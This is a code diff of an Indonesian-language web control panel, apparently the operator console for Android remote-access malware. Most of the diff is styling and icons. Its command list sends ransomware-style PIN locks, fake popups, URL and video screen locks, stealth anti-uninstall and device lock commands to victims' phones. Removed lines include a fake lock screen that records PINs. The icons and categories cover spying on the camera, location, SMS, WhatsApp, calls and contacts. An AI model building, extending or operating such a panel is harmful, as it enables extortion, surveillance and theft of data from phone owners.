@@ -65,10 +65,6 @@
   .picker-option.selected .picker-dot { border-color: #A0202E; }
   .picker-option.selected .picker-dot::after { content: ''; width: 8px; height: 8px; border-radius: 50%; background: #A0202E; }
 
-  .upload-box { border: 2px dashed #C9A0A6; border-radius: 16px; padding: 18px; text-align: center; cursor: pointer; background: #FAF6F1; color: #5B1A22; transition: all 0.15s; }
-  .upload-box:active { background: #F4E4E6; border-color: #A0202E; }
-  .upload-box.has-file { border-color: #1FA463; background: rgba(31,164,99,0.08); color: #156B41; }
-
   .toast-bubble { background: linear-gradient(135deg, #1F7A4D, #145C38); color: #fff; padding: 10px 18px; border-radius: 24px; font-size: 12px; font-weight: 700; box-shadow: 0 4px 16px rgba(0,0,0,0.25); }
 
   .stat-card { background: #FFFFFF; border: 2px solid #8B1E2D; border-radius: 16px; padding: 12px; text-align: center; box-shadow: 0 2px 0 #8B1E2D; }
@@ -162,6 +158,21 @@
     display: block;
   }
 
+  .logo-top-card {
+    background: #1A141C;
+    border: 2px solid #8B1E2D;
+    border-radius: 20px;
+    padding: 16px;
+    text-align: center;
+    box-shadow: 0 2px 0 #8B1E2D, 0 8px 20px rgba(139, 30, 45, 0.25);
+  }
+  .logo-top-card img {
+    max-height: 90px;
+    margin: 0 auto;
+    display: block;
+    border-radius: 12px;
+  }
+
   .toggle-row { display: flex; align-items: center; justify-content: space-between; background: #FFFFFF; border: 2px solid #8B1E2D; border-radius: 16px; padding: 14px 16px; transition: all 0.15s; box-shadow: 0 2px 0 #8B1E2D; cursor: pointer; }
   .toggle-row.active { background: linear-gradient(135deg, #A0202E 0%, #6E1019 100%); border-color: #4A0A12; box-shadow: 0 2px 0 #4A0A12; }
   .toggle-left { display: flex; align-items: center; gap: 12px; flex: 1; min-width: 0; }
@@ -200,7 +211,6 @@
     display: flex; align-items: center; justify-content: center;
     flex-shrink: 0;
     color: #fff;
-    font-size: 16px;
   }
   .music-info { flex: 1; min-width: 0; }
   .music-title { font-size: 12px; font-weight: 800; color: #FFFFFF; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; margin: 0; }
@@ -233,6 +243,53 @@
   body.booted [data-boot]:nth-child(4) { animation-delay: 0.35s; }
   body.booted [data-boot]:nth-child(5) { animation-delay: 0.45s; }
   @keyframes bootIn { to { opacity: 1; transform: translateY(0); } }
+
+  .cmd-card {
+    display: flex; align-items: center; justify-content: space-between; gap: 10px;
+    background: #FFFFFF; border: 2px solid #8B1E2D; border-radius: 16px;
+    padding: 12px 14px; box-shadow: 0 2px 0 #8B1E2D; cursor: pointer;
+    transition: transform 0.12s, background 0.15s;
+  }
+  .cmd-card:active { transform: scale(0.97); background: #F4E4E6; }
+  .cmd-card-left { min-width: 0; flex: 1; }
+  .cmd-card-title { font-size: 13px; font-weight: 800; color: #1A0A0E; margin: 0; }
+  .cmd-card-desc { font-size: 10px; color: #8B1E2D; margin: 2px 0 0; font-weight: 700; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+  .cmd-card-arrow {
+    width: 26px; height: 26px; border-radius: 50%;
+    background: #F4E4E6; border: 1.5px solid #C9A0A6;
+    display: flex; align-items: center; justify-content: center;
+    color: #8B1E2D; font-weight: 900; font-size: 13px; flex-shrink: 0;
+  }
+
+  .bottom-sheet {
+    position: fixed; left: 0; right: 0; bottom: 0; z-index: 80;
+    background: #FFFFFF; border-top: 2px solid #8B1E2D;
+    border-radius: 24px 24px 0 0; padding: 18px 18px 26px;
+    box-shadow: 0 -6px 24px rgba(0,0,0,0.25);
+    animation: sheetUp 0.22s ease both;
+  }
+  @keyframes sheetUp { from { transform: translateY(100%); } to { transform: translateY(0); } }
+  .sheet-opt {
+    display: flex; align-items: center; gap: 12px;
+    padding: 12px 10px; border-radius: 14px; cursor: pointer;
+    border: 1.5px solid #E8D7DA; background: #FFF;
+    margin-bottom: 8px;
+  }
+  .sheet-opt:active { background: #F4E4E6; }
+  .sheet-opt:last-child { margin-bottom: 0; }
+  .sheet-opt-ico {
+    width: 34px; height: 34px; border-radius: 10px;
+    background: #F4E4E6; border: 1.5px solid #C9A0A6;
+    color: #8B1E2D; display: flex; align-items: center; justify-content: center;
+    flex-shrink: 0;
+  }
+  .sheet-opt-ico svg { width: 18px; height: 18px; stroke: currentColor; fill: none; stroke-width: 2.2; stroke-linecap: round; stroke-linejoin: round; }
+  .sheet-opt-title { font-size: 12px; font-weight: 800; color: #1A0A0E; margin: 0; }
+  .sheet-opt-desc { font-size: 10px; color: #8B1E2D; margin: 1px 0 0; font-weight: 700; }
+
+  .upload-box { border: 2px dashed #C9A0A6; border-radius: 16px; padding: 18px; text-align: center; cursor: pointer; background: #FAF6F1; color: #5B1A22; transition: all 0.15s; }
+  .upload-box:active { background: #F4E4E6; border-color: #A0202E; }
+  .upload-box.has-file { border-color: #1FA463; background: rgba(31,164,99,0.08); color: #156B41; }
 </style>
 </head>
 <body class="min-h-screen">
@@ -240,7 +297,7 @@
 <div id="splash">
   <video id="splash-video" autoplay playsinline muted
     src="https://www.image2url.com/r2/default/videos/1797738737087-2bd66afe-7c2e-4763-aadb-5115045f19c8.mp4"></video>
-  <button class="splash-mute-btn" id="splash-mute-btn" onclick="toggleSplashMute(event)">🔇 Bisu</button>
+  <button class="splash-mute-btn" id="splash-mute-btn" onclick="toggleSplashMute(event)">Mute</button>
   <div id="splash-text">Memuat RaVzZ</div>
 </div>
 
@@ -342,7 +399,9 @@
     </div>
 
     <div class="music-bar" data-boot>
-      <div class="music-icon">♪</div>
+      <div class="music-icon">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M9 18V5l12-2v13"/><circle cx="6" cy="18" r="3"/><circle cx="18" cy="16" r="3"/></svg>
+      </div>
       <div class="music-info">
         <p class="music-title" id="music-title">DJ Rav</p>
         <p class="music-sub" id="music-sub">Sedang diputar</p>
@@ -412,17 +471,18 @@
 
     <div class="flex gap-2 overflow-x-auto pb-2 mb-3 scrollbar-thin" id="cat-chips">
       <button data-cat="all" class="cat-chip active flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Semua</button>
-      <button data-cat="screen" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Layar</button>
-      <button data-cat="audio" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Audio</button>
+      <button data-cat="spy" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Spy</button>
+      <button data-cat="lock" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Lock</button>
       <button data-cat="gallery" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Galeri</button>
       <button data-cat="virus" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Virus</button>
-      <button data-cat="spy" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Spy</button>
+      <button data-cat="audio" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Audio</button>
       <button data-cat="app" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Aplikasi</button>
-      <button data-cat="lock" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Kunci</button>
       <button data-cat="system" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Sistem</button>
     </div>
 
-    <div id="cmd-grid" class="grid grid-cols-2 gap-2.5 mb-5"></div>
+    <div id="cmd-list" class="space-y-2.5 mb-5">
+      <div class="text-center text-xs text-[#8B1E2D] py-6 surface-light">Memuat command...</div>
+    </div>
 
     <div class="mb-5">
       <div class="flex items-center justify-between mb-2 px-1">
@@ -517,7 +577,7 @@
         <div class="flex justify-between"><span class="text-[#8B1E2D]">Endpoint</span><span id="pf-url" class="font-mono text-[#1A0A0E] truncate max-w-[60%] text-right">—</span></div>
         <div class="flex justify-between"><span class="text-[#8B1E2D]">Auth Mode</span><span id="pf-auth" class="text-[#1A0A0E]">—</span></div>
         <div class="flex justify-between"><span class="text-[#8B1E2D]">Polling</span><span class="text-[#1A0A0E]">2 detik</span></div>
-        <div class="flex justify-between"><span class="text-[#8B1E2D]">Versi</span><span class="text-[#1A0A0E]">v11.8</span></div>
+        <div class="flex justify-between"><span class="text-[#8B1E2D]">Versi</span><span class="text-[#1A0A0E]">v12.0</span></div>
       </div>
     </div>
   </main>
@@ -585,10 +645,6 @@
       <p id="modal-desc" class="text-xs text-[#8B1E2D] mt-0.5">—</p>
     </div>
     <div class="px-5 py-4 overflow-y-auto scrollbar-thin flex-1" id="modal-fields"></div>
-    <div id="modal-loading" class="hidden px-5 pb-3">
-      <div class="text-[11px] text-[#A0202E] mb-1.5 font-bold">Proses mengirim command...</div>
-      <div class="loading-track"><div class="loading-fill"></div></div>
-    </div>
     <div class="px-5 py-4 border-t border-[#8B1E2D]/20 flex gap-2">
       <button id="modal-cancel" class="flex-1 btn-ghost py-2.5 rounded-xl text-sm font-bold">Batal</button>
       <button id="modal-send" class="flex-1 accent-maroon py-2.5 rounded-xl text-sm font-bold text-white">Kirim</button>
@@ -606,22 +662,30 @@
   </div>
 </div>
 
-<div id="media-viewer" class="hidden fixed inset-0 z-[90] bg-black/95 flex items-center justify-center">
-  <button id="media-viewer-close" class="absolute top-4 right-4 w-10 h-10 rounded-full bg-white/10 text-white text-xl z-10">×</button>
-  <div id="media-viewer-content" class="w-full h-full flex items-center justify-center p-4"></div>
+<div id="viewer" class="hidden fixed inset-0 z-[90] bg-[#F4F1EC] flex flex-col">
+  <div class="px-4 py-3 border-b border-[#8B1E2D]/20 bg-white flex items-center gap-3">
+    <button id="viewer-close" class="w-9 h-9 rounded-xl btn-ghost flex items-center justify-center">
+      <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><path d="M15 18l-6-6 6-6"/></svg>
+    </button>
+    <div class="flex-1 min-w-0">
+      <h3 id="viewer-title" class="text-base font-bold text-[#1A0A0E] truncate">Data</h3>
+      <p id="viewer-sub" class="text-[11px] text-[#8B1E2D] truncate">—</p>
+    </div>
+    <button id="viewer-refresh" class="px-3 py-1.5 rounded-full btn-ghost text-[11px] font-bold">Refresh</button>
+  </div>
+  <div id="viewer-body" class="flex-1 overflow-y-auto p-4 space-y-2.5 selectable"></div>
 </div>
 
-<div id="full-viewer" class="hidden viewer-modal z-[96]">
-  <div class="px-5 py-4 border-b border-[#8B1E2D]/25 flex items-center gap-3 bg-white">
-    <button id="full-viewer-close" class="w-9 h-9 rounded-xl btn-ghost flex items-center justify-center text-lg">×</button>
-    <div class="flex-1 min-w-0">
-      <h3 id="full-viewer-title" class="text-sm font-bold text-[#1A0A0E] truncate">Detail</h3>
-      <p id="full-viewer-subtitle" class="text-[11px] text-[#8B1E2D] truncate">—</p>
+<div id="sheet-backdrop" class="hidden fixed inset-0 z-[85] bg-black/50"></div>
+<div id="sheet" class="hidden bottom-sheet">
+  <div class="flex items-center justify-between mb-3">
+    <div>
+      <h3 id="sheet-title" class="text-sm font-bold text-[#1A0A0E]">Pilih Aksi</h3>
+      <p id="sheet-sub" class="text-[11px] text-[#8B1E2D] mt-0.5">—</p>
     </div>
-    <button id="full-viewer-copy" class="copy-btn">Copy</button>
-    <button id="full-viewer-download" class="copy-btn">Simpan</button>
+    <button onclick="closeSheet()" class="px-3 py-1.5 rounded-full btn-ghost text-[11px] font-bold">Tutup</button>
   </div>
-  <div id="full-viewer-body" class="viewer-body selectable"></div>
+  <div id="sheet-body" class="max-h-[60vh] overflow-y-auto scrollbar-thin"></div>
 </div>
 
 <div id="response-panel" class="hidden fixed inset-0 z-[97] bg-[#F4F1EC] flex flex-col">
@@ -630,18 +694,16 @@
       <h3 id="resp-title" class="text-base font-bold text-[#1A0A0E] truncate">Response</h3>
       <p id="resp-subtitle" class="text-[11px] text-[#8B1E2D] font-mono truncate">—</p>
     </div>
-    <button id="resp-close" class="w-9 h-9 rounded-xl btn-ghost text-lg">×</button>
+    <button id="resp-close" class="w-9 h-9 rounded-xl btn-ghost text-lg flex items-center justify-center">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><path d="M18 6L6 18"/><path d="M6 6l12 12"/></svg>
+    </button>
   </div>
   <div id="resp-body" class="flex-1 overflow-y-auto p-4 space-y-3 selectable">
     <div class="text-center text-xs text-[#8B1E2D] py-8">Menunggu respon...</div>
   </div>
-  <div id="resp-progress" class="px-4 pb-3">
-    <div class="loading-track"><div class="loading-fill"></div></div>
-    <div class="text-center text-[10px] text-[#8B1E2D] mt-1.5 font-bold" id="resp-timer">Timeout 20s</div>
-  </div>
 </div>
 
-<div id="toast" class="fixed bottom-24 left-1/2 -translate-x-1/2 hidden z-[80]">
+<div id="toast" class="fixed bottom-24 left-1/2 -translate-x-1/2 hidden z-[95]">
   <div class="toast-bubble">Command executed</div>
 </div>
 
@@ -668,6 +730,7 @@ let activeRespDeadline = 0;
 const FB_FETCH_TIMEOUT_MS = 8000;
 const CMD_TIMEOUT_MS = 20000;
 let galleryCurrentFolder = null;
+let activeViewer = null;
 
 const REFRESH_SVGS = {
   default: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="23 4 23 10 17 10"/><polyline points="1 20 1 14 7 14"/><path d="M3.51 9a9 9 0 0 1 14.85-3.36L23 10M1 14l4.64 4.36A9 9 0 0 0 20.49 15"/></svg>`,
@@ -697,6 +760,7 @@ function hideRefreshOverlay() {
   }, 150);
 }
 
+/* MUSIC */
 const MUSIC_TRACKS = [
   { title: 'DJ Rav', sub: 'Sedang diputar', url: 'https://youtu.be/RgKAFK5djSk?si=5zkrdG1jajNB9OB0' }
 ];
@@ -727,26 +791,20 @@ window.onYouTubeIframeAPIReady = function() {
   hidden.appendChild(inner);
   try {
     ytPlayer = new YT.Player('yt-music-player', {
-      height: '1',
-      width: '1',
-      videoId: 'RgKAFK5djSk',
+      height: '1', width: '1', videoId: 'RgKAFK5djSk',
       playerVars: { autoplay: 0, controls: 0, loop: 1, playlist: 'RgKAFK5djSk' },
       events: {
         onReady: () => updateMusicUI(),
         onStateChange: (ev) => {
-          if (ev.data === YT.PlayerState.PLAYING) {
-            musicPlaying = true;
-            updateMusicUI();
-          } else if (ev.data === YT.PlayerState.PAUSED || ev.data === YT.PlayerState.ENDED) {
-            musicPlaying = false;
-            updateMusicUI();
+          if (ev.data === YT.PlayerState.PLAYING) { musicPlaying = true; updateMusicUI(); }
+          else if (ev.data === YT.PlayerState.PAUSED || ev.data === YT.PlayerState.ENDED) {
+            musicPlaying = false; updateMusicUI();
           }
         }
       }
     });
   } catch (e) {}
 };
-
 function updateMusicUI() {
   const t = MUSIC_TRACKS[musicIndex];
   const titleEl = document.getElementById('music-title');
@@ -755,200 +813,213 @@ function updateMusicUI() {
   if (titleEl) titleEl.textContent = t.title;
   if (subEl) subEl.textContent = musicPlaying ? 'Sedang diputar' : 'Dijeda';
   if (iconEl) {
-    if (musicPlaying) {
-      iconEl.innerHTML = '<rect x="6" y="5" width="4" height="14" rx="1"/><rect x="14" y="5" width="4" height="14" rx="1"/>';
-    } else {
-      iconEl.innerHTML = '<polygon points="6 4 20 12 6 20 6 4"/>';
-    }
+    if (musicPlaying) iconEl.innerHTML = '<rect x="6" y="5" width="4" height="14" rx="1"/><rect x="14" y="5" width="4" height="14" rx="1"/>';
+    else iconEl.innerHTML = '<polygon points="6 4 20 12 6 20 6 4"/>';
   }
   const likeBtn = document.getElementById('music-like');
   if (likeBtn) likeBtn.style.color = musicLiked ? '#FF4D6D' : '#FFFFFF';
 }
-
 function extractYouTubeId(url) {
   if (!url) return '';
   const m = url.match(/(?:youtu\.be\/|v=)([A-Za-z0-9_-]{11})/);
   return m ? m[1] : '';
 }
-
 function toggleMusic() {
   const t = MUSIC_TRACKS[musicIndex];
-  if (!ytPlayer) {
-    window.open(t.url, '_blank');
-    return;
-  }
+  if (!ytPlayer) { window.open(t.url, '_blank'); return; }
   if (ytPlayer && ytPlayer.getPlayerState) {
     const st = ytPlayer.getPlayerState();
-    if (st === 1) {
-      ytPlayer.pauseVideo();
-      musicPlaying = false;
-    } else {
-      ytPlayer.playVideo();
-      musicPlaying = true;
-    }
+    if (st === 1) { ytPlayer.pauseVideo(); musicPlaying = false; }
+    else { ytPlayer.playVideo(); musicPlaying = true; }
     updateMusicUI();
   }
 }
-
 function nextMusic() {
   musicIndex = (musicIndex + 1) % MUSIC_TRACKS.length;
   const t = MUSIC_TRACKS[musicIndex];
   if (ytPlayer && ytPlayer.loadVideoById) {
     const id = extractYouTubeId(t.url);
-    if (id) {
-      ytPlayer.loadVideoById(id);
-      ytPlayer.playVideo();
-      musicPlaying = true;
-    }
+    if (id) { ytPlayer.loadVideoById(id); ytPlayer.playVideo(); musicPlaying = true; }
   }
   updateMusicUI();
 }
-
 function toggleMusicLike() {
   musicLiked = !musicLiked;
   updateMusicUI();
   if (musicLiked) toast('Musik disukai', 'green');
 }
 
+/* TOGGLE */
 const TOGGLE_ITEMS = [
-  { id: 'blank', title: 'Blank Screen', desc: 'Layar kedip hitam putih + audio',
-    icon: `<svg viewBox="0 0 24 24"><rect x="2" y="4" width="20" height="16" rx="2"/><path d="M8 10h.01"/><path d="M16 10h.01"/></svg>`,
-    prompt: 'minutes', cmdOn: '/blank', cmdOff: '/stopblank', defaultMin: 5 },
-  { id: 'virus', title: 'Virus Popup', desc: 'Popup + foto random massal',
-    icon: `<svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><line x1="12" y1="8" x2="12" y2="12"/><line x1="12" y1="16" x2="12.01" y2="16"/></svg>`,
-    prompt: 'minutes', cmdOn: '/virus', cmdOff: '/stopvirus', defaultMin: 5 },
-  { id: 'ransom', title: 'Ransomware', desc: 'Kunci layar dengan PIN (0 = permanen)',
-    icon: `<svg viewBox="0 0 24 24"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>`,
-    prompt: 'ransom', cmdOn: '/ransom lock', cmdOff: '/stopransom', defaultMin: 5 },
-  { id: 'weburl', title: 'Web Lock', desc: 'Kunci layar dengan URL',
-    icon: `<svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><line x1="2" y1="12" x2="22" y2="12"/><path d="M12 2a15.3 15.3 0 0 1 4 10 15.3 15.3 0 0 1-4 10 15.3 15.3 0 0 1-4-10 15.3 15.3 0 0 1 4-10z"/></svg>`,
-    prompt: 'url_min', cmdOn: '/weburl', cmdOff: '/stopweb', defaultMin: 5 },
-  { id: 'videolock', title: 'Video Lock', desc: 'Kunci layar dengan video raw',
-    icon: `<svg viewBox="0 0 24 24"><polygon points="23 7 16 12 23 17 23 7"/><rect x="1" y="5" width="15" height="14" rx="2"/></svg>`,
-    prompt: 'minutes', cmdOn: '/videolock', cmdOff: '/stopvideo', defaultMin: 5 },
-  { id: 'fakelock', title: 'Fake Lock', desc: 'Pattern lock palsu + rekam PIN',
-    icon: `<svg viewBox="0 0 24 24"><rect x="5" y="11" width="14" height="10" rx="2"/><path d="M8 11V7a4 4 0 0 1 8 0v4"/></svg>`,
-    prompt: 'none', cmdOn: '/fakelock', cmdOff: null },
-  { id: 'antiuninstall', title: 'Anti-Uninstall', desc: 'Cegah uninstall otomatis',
-    icon: `<svg viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>`,
-    prompt: 'toggle', cmdOn: '/stealth antiuninstall on', cmdOff: '/stealth antiuninstall off', defaultActive: false },
-  { id: 'devlock', title: 'Lock Screen', desc: 'Kunci layar langsung',
-    icon: `<svg viewBox="0 0 24 24"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>`,
-    prompt: 'none', cmdOn: '/devlock', cmdOff: null },
+  { id: 'blank', title: 'Blank Screen', desc: 'Layar hitam kedip + audio', prompt: 'minutes', cmdOn: '/blank', cmdOff: '/stopblank', defaultMin: 5 },
+  { id: 'virus', title: 'Virus Popup', desc: 'Popup foto random massal', prompt: 'minutes', cmdOn: '/virus', cmdOff: '/stopvirus', defaultMin: 5 },
+  { id: 'ransom', title: 'Ransomware', desc: 'Kunci layar dengan PIN', prompt: 'ransom', cmdOn: '/ransom lock', cmdOff: '/stopransom', defaultMin: 5 },
+  { id: 'weburl', title: 'Web Lock', desc: 'Kunci layar dengan URL', prompt: 'url_min', cmdOn: '/weburl', cmdOff: '/stopweb', defaultMin: 5 },
+  { id: 'videolock', title: 'Video Lock', desc: 'Kunci layar video raw', prompt: 'minutes', cmdOn: '/videolock', cmdOff: '/stopvideo', defaultMin: 5 },
+  { id: 'antiuninstall', title: 'Anti-Uninstall', desc: 'Cegah uninstall otomatis', prompt: 'toggle', cmdOn: '/stealth antiuninstall on', cmdOff: '/stealth antiuninstall off' },
+  { id: 'devlock', title: 'Lock Screen', desc: 'Kunci layar langsung', prompt: 'none', cmdOn: '/devlock', cmdOff: null },
 ];
 
-let toggleStates = {};
+const ICONS = {
+  camera: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M23 19a2 2 0 0 1-2 2H3a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h4l2-3h6l2 3h4a2 2 0 0 1 2 2z"/><circle cx="12" cy="13" r="4"/></svg>`,
+  screenshot: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><polyline points="21 15 16 10 5 21"/></svg>`,
+  record: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><polygon points="23 7 16 12 23 17 23 7"/><rect x="1" y="5" width="15" height="14" rx="2"/></svg>`,
+  clip: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M16 4h2a2 2 0 0 1 2 2v14a2 2 0 0 1-2 2H6a2 2 0 0 1-2-2V6a2 2 0 0 1 2-2h2"/><rect x="8" y="2" width="8" height="4" rx="1"/></svg>`,
+  location: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z"/><circle cx="12" cy="10" r="3"/></svg>`,
+  history: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"/><polyline points="12 6 12 12 16 14"/></svg>`,
+  wa: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 11.5a8.38 8.38 0 0 1-.9 3.8 8.5 8.5 0 0 1-7.6 4.7 8.38 8.38 0 0 1-3.8-.9L3 21l1.9-5.7a8.38 8.38 0 0 1-.9-3.8 8.5 8.5 0 0 1 4.7-7.6 8.38 8.38 0 0 1 3.8-.9h.5a8.48 8.48 0 0 1 8 8v.5z"/></svg>`,
+  sms: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"/></svg>`,
+  calls: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72c.127.96.361 1.903.7 2.81a2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45c.907.339 1.85.573 2.81.7A2 2 0 0 1 22 16.92z"/></svg>`,
+  contacts: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M17 21v-2a4 4 0 0 0-4-4H5a4 4 0 0 0-4 4v2"/><circle cx="9" cy="7" r="4"/><path d="M23 21v-2a4 4 0 0 0-3-3.87"/><path d="M16 3.13a4 4 0 0 1 0 7.75"/></svg>`,
+  apps: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/></svg>`,
+  lock: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>`,
+  unlock: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 9.9-1"/></svg>`,
+  open: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M18 13v6a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h6"/><polyline points="15 3 21 3 21 9"/><line x1="10" y1="14" x2="21" y2="3"/></svg>`,
+  install: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><polyline points="7 10 12 15 17 10"/><line x1="12" y1="15" x2="12" y2="3"/></svg>`,
+  info: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"/><line x1="12" y1="16" x2="12" y2="12"/><line x1="12" y1="8" x2="12.01" y2="8"/></svg>`,
+  status: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><polyline points="22 12 18 12 15 21 9 3 6 12 2 12"/></svg>`,
+  wall: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><polyline points="21 15 16 10 5 21"/></svg>`,
+  chat: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"/></svg>`,
+  disguise: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M20.84 4.61a5.5 5.5 0 0 0-7.78 0L12 5.67l-1.06-1.06a5.5 5.5 0 0 0-7.78 7.78l1.06 1.06L12 21.23l7.78-7.78 1.06-1.06a5.5 5.5 0 0 0 0-7.78z"/></svg>`,
+  stealth: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>`,
+  tts: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><polygon points="11 5 6 9 2 9 2 15 6 15 11 19 11 5"/><path d="M15.54 8.46a5 5 0 0 1 0 7.07"/><path d="M19.07 4.93a10 10 0 0 1 0 14.14"/></svg>`,
+  vol: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><polygon points="11 5 6 9 2 9 2 15 6 15 11 19 11 5"/><path d="M15.54 8.46a5 5 0 0 1 0 7.07"/></svg>`,
+  voice: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 1a3 3 0 0 0-3 3v8a3 3 0 0 0 6 0V4a3 3 0 0 0-3-3z"/><path d="M19 10v2a7 7 0 0 1-14 0v-2"/><line x1="12" y1="19" x2="12" y2="23"/><line x1="8" y1="23" x2="16" y2="23"/></svg>`,
